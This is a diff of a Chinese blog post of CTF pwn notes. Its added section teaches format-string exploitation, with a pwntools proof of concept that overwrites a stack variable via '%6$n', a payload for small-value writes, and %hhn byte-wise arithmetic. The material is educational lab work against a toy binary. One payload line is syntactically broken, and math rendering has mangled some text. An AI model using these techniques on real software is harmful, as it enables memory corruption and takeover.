@@ -28,7 +28,7 @@
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://yzsandwimages.oss-cn-beijing.aliyuncs.com/img/pwn%E8%AE%B0%E5%BD%95.png">
 <meta property="article:published_time" content="2025-05-14T06:42:45.000Z">
-<meta property="article:modified_time" content="2026-01-22T08:58:37.317Z">
+<meta property="article:modified_time" content="2026-11-12T07:45:00.768Z">
 <meta property="article:author" content="5Y2z">
 <meta property="article:tag" content="pwn">
 <meta name="twitter:card" content="summary_large_image">
@@ -236,7 +236,7 @@
       <span class="post-meta mr-2">
         <i class="iconfont icon-chart"></i>
         
-          13k 字
+          15k 字
         
       </span>
     
@@ -247,7 +247,7 @@
         
         
         
-          108 分钟
+          122 分钟
         
       </span>
     
@@ -690,6 +690,7 @@
 <p>我们看栈上的情况，接下来代码不会再将08x.%08x.%08x当作字符串输出，而是输出其为正常格式化字符串，也就是其会解析栈上的地址作为%x的参数输出，继续运行，我们可以得到如下结果去，确实和想象中的一样。</p>
 <p><img src="https://yzsandwimages.oss-cn-beijing.aliyuncs.com/img/image-20251222210207367.png" srcset="/img/loading.gif" lazyload alt="image-20251222210207367"></p>
 <p>当然，我们也可以使用 %p 来获取数据，如下</p>
+<p><img src="https://yzsandwimages.oss-cn-beijing.aliyuncs.com/img/image-20261104235250622.png" srcset="/img/loading.gif" lazyload alt="image-20261104235250622"></p>
 <blockquote>
 <p>这里需要注意的是，并不是每次得到的结果都一样 ，因为栈上的数据会因为每次分配的内存页不同而有所不同，这是因为栈是不对内存页做初始化的。</p>
 </blockquote>
@@ -734,7 +735,11 @@
 <h3 id="覆盖内存">覆盖内存</h3>
 <p>使用这样的代码作为例子</p>
 <figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><code class="hljs c"><span class="hljs-comment">/* example/overflow/overflow.c */</span><br><span class="hljs-meta">#<span class="hljs-keyword">include</span> <span class="hljs-string">&lt;stdio.h&gt;</span></span><br><span class="hljs-type">int</span> a = <span class="hljs-number">123</span>, b = <span class="hljs-number">456</span>;<br><span class="hljs-type">int</span> <span class="hljs-title function_">main</span><span class="hljs-params">()</span> &#123;<br>  <span class="hljs-type">int</span> c = <span class="hljs-number">789</span>;<br>  <span class="hljs-type">char</span> s[<span class="hljs-number">100</span>];<br>  <span class="hljs-built_in">printf</span>(<span class="hljs-string">&quot;%p\n&quot;</span>, &amp;c);<br>  <span class="hljs-built_in">scanf</span>(<span class="hljs-string">&quot;%s&quot;</span>, s);<br>  <span class="hljs-built_in">printf</span>(s);<br>  <span class="hljs-keyword">if</span> (c == <span class="hljs-number">16</span>) &#123;<br>    <span class="hljs-built_in">puts</span>(<span class="hljs-string">&quot;modified c.&quot;</span>);<br>  &#125; <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (a == <span class="hljs-number">2</span>) &#123;<br>    <span class="hljs-built_in">puts</span>(<span class="hljs-string">&quot;modified a for a small number.&quot;</span>);<br>  &#125; <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (b == <span class="hljs-number">0x12345678</span>) &#123;<br>    <span class="hljs-built_in">puts</span>(<span class="hljs-string">&quot;modified b for a big number!&quot;</span>);<br>  &#125;<br>  <span class="hljs-keyword">return</span> <span class="hljs-number">0</span>;<br>&#125;<br></code></pre></td></tr></table></figure>
-<p>构造如下payload来覆盖某个地址的变量</p>
+<blockquote>
+<p>我们的目的是在printf进行输出时，我们所输入的字符s中的数据被当作参数来读取栈中的地址，我们可以使用<span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML"><semantics><mrow><mi>n</mi><mtext>格式说明符，这个符号会统计出现在</mtext></mrow><annotation encoding="application/x-tex">n格式说明符，这个符号会统计出现在</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:0.6833em;"></span><span class="mord mathnormal">n</span><span class="mord cjk_fallback">格式说明符，这个符号会统计出现在</span></span></span></span>n之前的字符数，并将该值赋值给参数变量，当然这里会将值赋值给参数变量的地址，类似于赋值给&amp;s。也就是说当我们将我们想写入的地址放置到我们构造的字符串的首位，这样我们读取我们构造的字符串时，我们可以读取到字符串本身的变量。</p>
+<p>这么说有点抽象，但是结合泄露任意地址内存可以得出，我们其实通过字符串s构造了一个&quot;%p&quot;，这时我们忽略掉字符串s，因为它在调用的时候传入的就是&quot;%p&quot;，所以最后&quot;%p&quot;在printf函数中运行时，会读取&amp;s。我们不难得出程序的局部数组在进入<code>printf</code> 之前就已经存在于 <code>main</code> 的栈帧中，但是最后这个栈中的s和printf中的调用参数之间的间隔就需要我们进行调试了。</p>
+</blockquote>
+<p>因此构造如下payload来覆盖某个地址的变量</p>
 <figure class="highlight excel"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs excel">...[overwrite addr]....%[overwrite <span class="hljs-built_in">offset</span>]$<span class="hljs-built_in">n</span><br></code></pre></td></tr></table></figure>
 <p>其中… 表示我们的填充内容，overwrite addr 表示我们所要覆盖的地址，overwrite offset 地址表示我们所要覆盖的地址存储的位置为输出函数的格式化字符串的第几个参数。简单来说利用过程就是<strong>使用overwrite offset找到需要覆盖的地址存储的位置，然后%n会将格式化字符串中的overwrite addr当作参数写入</strong>。所以一般来说，也是如下步骤</p>
 <ul>
@@ -742,9 +747,81 @@
 <li>确定相对偏移</li>
 <li>进行覆盖</li>
 </ul>
-<h4 id="覆盖栈内存">覆盖栈内存</h4>
+<h4 id="覆盖任意地址内存">覆盖任意地址内存</h4>
 <p><strong>确定覆盖地址</strong></p>
 <p>首先，我们自然是来想办法知道栈变量 c 的地址。由于目前几乎上所有的程序都开启了 aslr 保护，所以栈的地址一直在变，所以我们这里故意输出了 c 变量的地址。</p>
+<p><strong>确定覆盖偏移</strong></p>
+<p>随后我们来看一下栈上的布局来确定输入的格式化字符串也就是变量s在栈中的位置。</p>
+<p><img src="https://yzsandwimages.oss-cn-beijing.aliyuncs.com/img/image-20261105001555290.png" srcset="/img/loading.gif" lazyload alt="image-20261105001555290"></p>
+<p>不难观察到这其中就差了5个参数，也就是字符串s可以当作第六个参数。所以我们可以构造出<code>想覆盖的addr</code>+<code>字符串填充到想覆盖的数字</code>+<code>%6$n</code></p>
+<p>因此我们可以写poc如下（构造地址四字节+字符串12字节等于16字节）：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span> *<br><br>sh = process(<span class="hljs-string">&#x27;./recovermem&#x27;</span>)<br>c_addr = <span class="hljs-built_in">int</span>(sh.recvuntil(<span class="hljs-string">&#x27;\n&#x27;</span>, drop=<span class="hljs-literal">True</span>), <span class="hljs-number">16</span>)<br><span class="hljs-built_in">print</span>(<span class="hljs-built_in">hex</span>(c_addr))<br>payload = p32(c_addr) + <span class="hljs-string">b&#x27;A&#x27;</span> * <span class="hljs-number">12</span> + <span class="hljs-string">b&#x27;%6$n&#x27;</span><br><span class="hljs-built_in">print</span>(payload)<br><span class="hljs-comment">#gdb.attach(sh)</span><br>sh.sendline(payload)<br><span class="hljs-built_in">print</span>(sh.recv())<br>sh.interactive()<br></code></pre></td></tr></table></figure>
+<p>最终结果成功覆盖栈上内存：</p>
+<p><img src="https://yzsandwimages.oss-cn-beijing.aliyuncs.com/img/image-20261105003655367.png" srcset="/img/loading.gif" lazyload alt="image-20261105003655367"></p>
+<h4 id="覆盖任意数值">覆盖任意数值</h4>
+<p><strong>覆盖小数字</strong></p>
+<p>我们上一步已经可以覆盖任意地址了，只需要把对应的地址填入第一位，但是我们想一下，如果我们需要一个比<strong>机器字长小的数字</strong>呢。这时候显然需要覆盖的地址就不能放在第一位了，因为地址占用机器字长个 (4 或 8) 字节。</p>
+<blockquote>
+<p>或许我们可以使用整形溢出来修改对应的地址的值，但是这样将面临着我们得一次输出大量的内容。而这，一般情况下，基本都不会攻击成功。</p>
+</blockquote>
+<p>聪明的小伙伴可能已经想到，那我们把地址放到填充的字符串后不就行了，没错这就是解决办法，同时我们还需要调整[overwrite offset]<span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML"><semantics><mrow><mi>n</mi><mtext>的数值，偏移需要重新计算。那么我们的格式化字符串将会变为：</mtext><mi mathvariant="normal">‘</mi><mi>A</mi><mi>A</mi><mo>+</mo></mrow><annotation encoding="application/x-tex">n的数值，偏移需要重新计算。那么我们的格式化字符串将会变为：`AA+%k</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:0.7778em;vertical-align:-0.0833em;"></span><span class="mord mathnormal">n</span><span class="mord cjk_fallback">的数值，偏移需要重新计算。那么我们的格式化字符串将会变为：</span><span class="mord">‘</span><span class="mord mathnormal">AA</span><span class="mord">+</span></span></span></span>n+addr`</p>
+<p>此时对应的存储的格式化字符串已经占据了6个字符的位置，如果我们再添加两个字符AA，那么其实 AA%k 就是第6个参数，$naddr其实就是第7个参数，后面我们如果跟上我们要覆盖的地址，那就是第8个参数，所以如果我们这里设置k为8，其实就可以覆盖了。</p>
+<p>假设我们想修改 <code>.data</code> 段的全局变量 <code>a</code>。</p>
+<p>假设<code>a</code>的地址为<code>0x0804a024</code>，那么直接把目标地址换成 <code>a</code> 的地址：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs python">payload =  + <span class="hljs-string">b&#x27;AA&#x27;</span> + <span class="hljs-string">b&#x27;%8$n&#x27;</span> + p32(<span class="hljs-number">0x0804a024</span>)<br></code></pre></td></tr></table></figure>
+<p>就能把<code>a</code>修改为2，前提是该地址在当前进程中有效且可写，且地址字节能够完整地通过输入函数。</p>
+<p><strong>覆盖大数字</strong></p>
+<p>上面介绍了覆盖小数字，这里我们介绍如何覆盖大数字。上面我们也说了，我们可以选择直接一次性输出大数字个字节来进行覆盖，但是这样基本也不会成功，因为太长了。而且即使成功，我们一次性等待的时间也太长了，那么有没有什么比较好的方式呢？自然是有了。</p>
+<p>不过在介绍之前，我们得先再简单了解一下，变量在内存中的存储格式。首先，所有的变量在内存中都是以字节进行存储的。此外，在 x86 和 x64 的体系结构中，变量的存储格式为以小端存储，即最低有效位存储在低地址。举个例子，0x12345678 在内存中由低地址到高地址依次为 \ x78\x56\x34\x12。再者，我们可以回忆一下格式化字符串里面的标志，可以发现有这么两个标志：</p>
+<figure class="highlight arduino"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs arduino">hh 对于整数类型，printf期待一个从<span class="hljs-type">char</span>提升的<span class="hljs-type">int</span>尺寸的整型参数。<br>h  对于整数类型，printf期待一个从<span class="hljs-type">short</span>提升的<span class="hljs-type">int</span>尺寸的整型参数。<br></code></pre></td></tr></table></figure>
+<p>也就是说</p>
+<table>
+<thead>
+<tr>
+<th>格式</th>
+<th>写入大小</th>
+<th>写入的内容</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>%n</code></td>
+<td>4 字节</td>
+<td>完整的输出字符计数（int）</td>
+</tr>
+<tr>
+<td><code>%hn</code></td>
+<td>2 字节</td>
+<td>输出字符计数的低 16 位</td>
+</tr>
+<tr>
+<td><code>%hhn</code></td>
+<td>1 字节</td>
+<td>输出字符计数的低 8 位</td>
+</tr>
+</tbody>
+</table>
+<p>例如，假设printf已经输出了300个字符，也就是$$300=0x012c$$，那么：</p>
+<ul>
+<li><code>%n</code> 写入 <code>0x0000012c</code>。</li>
+<li><code>%hn</code> 写入 <code>0x012c</code>。</li>
+<li><code>%hhn</code> 写入 <code>0x2c</code>。</li>
+</ul>
+<p>所以我们如果想要写入两位16进制的话也就相当于$$300\bmod256=44=0x2c$$，也即是$$%hhn 写入值=已输出字符数\mod256$$</p>
+<p>即我们希望将按照如下方式进行覆盖，前面为覆盖地址，后面为覆盖内容。</p>
+<figure class="highlight dns"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs dns"><span class="hljs-number">0</span>x<span class="hljs-number">0804a024</span> \x78<br><span class="hljs-number">0</span>x<span class="hljs-number">0804A025</span> \x56<br><span class="hljs-number">0</span>x<span class="hljs-number">0804A026</span> \x34<br><span class="hljs-number">0</span>x<span class="hljs-number">0804A027</span> \x12<br></code></pre></td></tr></table></figure>
+<p>它们对应的十进制数字是：</p>
+<figure class="highlight basic"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs basic"><span class="hljs-symbol">120 </span>→ <span class="hljs-number">86</span> → <span class="hljs-number">52</span> → <span class="hljs-number">18</span><br></code></pre></td></tr></table></figure>
+<p><code>printf</code> 已经输出的字符数量只会增加，不会减少。这意味着我们不能在输出 120 个字符后，让总计数直接变回 86。但 <code>%hhn</code> 只关心输出数量的低 8 位，也就是对 256 取模后的结果，所以：</p>
+<p><span class="katex-display"><span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML" display="block"><semantics><mrow><mn>120</mn><mtext> </mtext><mo lspace="0.22em" rspace="0.22em"><mrow><mi mathvariant="normal">m</mi><mi mathvariant="normal">o</mi><mi mathvariant="normal">d</mi></mrow></mo><mtext> </mtext><mn>256</mn><mo>=</mo><mn>120</mn><mo>=</mo><mn>0</mn><mi>x</mi><mn>78</mn></mrow><annotation encoding="application/x-tex">120\bmod256=120=0x78
+</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:0.6944em;"></span><span class="mord">120</span><span class="mspace" style="margin-right:0.0556em;"></span><span class="mspace" style="margin-right:0.2222em;"></span><span class="mbin"><span class="mord"><span class="mord mathrm">mod</span></span></span><span class="mspace" style="margin-right:0.0556em;"></span><span class="mspace" style="margin-right:0.2222em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">256</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">120</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">0</span><span class="mord mathnormal">x</span><span class="mord">78</span></span></span></span></span></p>
+<p><span class="katex-display"><span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML" display="block"><semantics><mrow><mn>342</mn><mtext> </mtext><mo lspace="0.22em" rspace="0.22em"><mrow><mi mathvariant="normal">m</mi><mi mathvariant="normal">o</mi><mi mathvariant="normal">d</mi></mrow></mo><mtext> </mtext><mn>256</mn><mo>=</mo><mn>86</mn><mo>=</mo><mn>0</mn><mi>x</mi><mn>56</mn></mrow><annotation encoding="application/x-tex">342\bmod256=86=0x56
+</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:0.6944em;"></span><span class="mord">342</span><span class="mspace" style="margin-right:0.0556em;"></span><span class="mspace" style="margin-right:0.2222em;"></span><span class="mbin"><span class="mord"><span class="mord mathrm">mod</span></span></span><span class="mspace" style="margin-right:0.0556em;"></span><span class="mspace" style="margin-right:0.2222em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">256</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">86</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">0</span><span class="mord mathnormal">x</span><span class="mord">56</span></span></span></span></span></p>
+<p><span class="katex-display"><span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML" display="block"><semantics><mrow><mn>564</mn><mtext> </mtext><mo lspace="0.22em" rspace="0.22em"><mrow><mi mathvariant="normal">m</mi><mi mathvariant="normal">o</mi><mi mathvariant="normal">d</mi></mrow></mo><mtext> </mtext><mn>256</mn><mo>=</mo><mn>52</mn><mo>=</mo><mn>0</mn><mi>x</mi><mn>34</mn></mrow><annotation encoding="application/x-tex">564\bmod256=52=0x34
+</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:0.6944em;"></span><span class="mord">564</span><span class="mspace" style="margin-right:0.0556em;"></span><span class="mspace" style="margin-right:0.2222em;"></span><span class="mbin"><span class="mord"><span class="mord mathrm">mod</span></span></span><span class="mspace" style="margin-right:0.0556em;"></span><span class="mspace" style="margin-right:0.2222em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">256</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">52</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">0</span><span class="mord mathnormal">x</span><span class="mord">34</span></span></span></span></span></p>
+<p><span class="katex-display"><span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML" display="block"><semantics><mrow><mn>786</mn><mtext> </mtext><mo lspace="0.22em" rspace="0.22em"><mrow><mi mathvariant="normal">m</mi><mi mathvariant="normal">o</mi><mi mathvariant="normal">d</mi></mrow></mo><mtext> </mtext><mn>256</mn><mo>=</mo><mn>18</mn><mo>=</mo><mn>0</mn><mi>x</mi><mn>12</mn></mrow><annotation encoding="application/x-tex">786\bmod256=18=0x12
+</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:0.6944em;"></span><span class="mord">786</span><span class="mspace" style="margin-right:0.0556em;"></span><span class="mspace" style="margin-right:0.2222em;"></span><span class="mbin"><span class="mord"><span class="mord mathrm">mod</span></span></span><span class="mspace" style="margin-right:0.0556em;"></span><span class="mspace" style="margin-right:0.2222em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">256</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">18</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="base"><span class="strut" style="height:0.6444em;"></span><span class="mord">0</span><span class="mord mathnormal">x</span><span class="mord">12</span></span></span></span></span></p>
+<p>虽然输出数量从 120 增加到 786，但写入的值可以从 <code>0x78</code> 变成 <code>0x12</code>。</p>
 <h1 id="天璇战队2025招新">天璇战队2025招新</h1>
 <h2 id="ret">ret</h2>
 <p><img src="https://yzsandwimages.oss-cn-beijing.aliyuncs.com/img/image-20251011153617006.png" srcset="/img/loading.gif" lazyload alt="image-20251011153617006"></p>
@@ -769,7 +846,6 @@
 <p>题目提示的很明显，ret2libc的题，看看基本情况</p>
 <p><img src="https://yzsandwimages.oss-cn-beijing.aliyuncs.com/img/image-20251011172432843.png" srcset="/img/loading.gif" lazyload alt="image-20251011172432843"></p>
 <p>栈不可执行，无所谓，libc也不需要执行栈中代码，查看一下</p>
-<p><img src="C:%5CUsers%5C24512%5CAppData%5CRoaming%5CTypora%5Ctypora-user-images%5Cimage-20251011172932377.png" srcset="/img/loading.gif" lazyload alt="image-20251011172932377"></p>
 <p>简单的栈溢出，查看后发现可用函数中没有system，字符串中也没有&quot;/bin/sh&quot;，但是可以找到puts函数，那么显而易见需要plt表来泄露偏移地址，找到system函数即可。先找填充：</p>
 <p><img src="https://yzsandwimages.oss-cn-beijing.aliyuncs.com/img/image-20251011173630256.png" srcset="/img/loading.gif" lazyload alt="image-20251011173630256"></p>
 <p>接下来构造栈，首先调用puts函数，泄露puts和gets的got表地址，随后再计算偏移偏移，构造出system函数在got表中的地址，最后调用system函数获取控制权限。64位系统调用函数传参通过rdi rsi这样的方式传，详情上网搜。找一下rdi和ret：<br>
